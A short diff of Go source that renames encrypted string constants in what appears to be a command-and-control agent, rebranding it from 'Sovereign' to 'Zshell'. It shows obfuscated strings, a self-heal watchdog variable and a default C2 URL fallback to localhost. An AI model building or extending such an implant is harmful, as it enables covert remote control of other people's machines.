@@ -64,10 +64,10 @@ const (
 	SC2Mode = "afeaf44263386975:yYudLgxODAc=" // "failover"
 
 	// Agent banner
-	SSovereign = "ab450d5a13dabb548c96ac:8BZiLHao3j3r+PE=" // "[Sovereign]"
+	SZshell = "f96425c1613ee5d5:oj5WqQRSiYg=" // "[Zshell]"
 
 	// Self-heal watchdog marker (env var the watcher reads).
-	SWatchdogEnv = "c03f2fe20e20d27ce8fda64c:k3B5p1xlmzumovEI" // "SOVEREIGN_WD"
+	SWatchdogEnv = "00644d3918061c1a67:WjcFfFRKQ00j" // "ZSHELL_WD"
 
 	// Default C2 URL fallback (used only when no config blob is injected)
 	SC2DefaultURL = "48b37a32e5dd291af634488823fc2aacae9f43c43b:IMcOQt/yBivEA2a4DcwEnZSnc/wL" // "http://127.0.0.1:8080"
